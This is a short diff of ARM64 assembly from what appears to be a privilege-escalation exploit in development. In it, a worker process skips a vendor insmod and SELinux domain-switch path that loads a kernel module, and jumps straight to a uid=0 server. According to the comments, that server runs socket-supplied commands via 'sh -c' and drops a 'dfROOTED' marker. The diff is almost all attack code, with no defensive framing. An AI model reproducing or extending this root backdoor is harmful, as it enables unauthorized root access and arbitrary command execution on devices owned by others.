@@ -154,10 +154,10 @@ hk_ok:
     // ── worker child ──────────────────────────────────────────────────────
     // frame: [0..24] argv/status, [28] logfd, [32..56] sockaddr, [64..] logm
     sub     sp, sp, 192
-    // grandchild (ko via vendor insmod, PROVEN vehicle): attr-write to
-    // vendor_modprobe (load-bearing domain!), argv [insmod, ko_target],
-    // clone+wait, dfr0/dfr1 markers, then server below (ko-first!).
-    mov     x0, #SIGCHLD
+    // HZH4 V8 partial ablation: bypass the original grandchild/vendor
+    // insmod path and enter the uid=0 server directly. Original code below
+    // remains byte-for-byte intact but is unreachable through this branch.
+    b       start_server        // HZH4 partial: uid=0 daemon without df_self
     mov     x1, xzr
     mov     x2, xzr
     mov     x3, xzr
@@ -188,6 +188,7 @@ g_mkrc:
     svc     0
     ldr     w1, [sp, 20]          // raw status: 0 <=> exit 0
     cbnz    w1, worker_cleanup    // ko failed: nothing downstream works
+start_server:
     // dispatch server: EMPTY command = zero-fork probe (worker
     // creates dfROOTED itself, no fork/exec); otherwise fork + exec
     // sh -c <buf> (echo/touch ladder) with raw wait status into dfws.
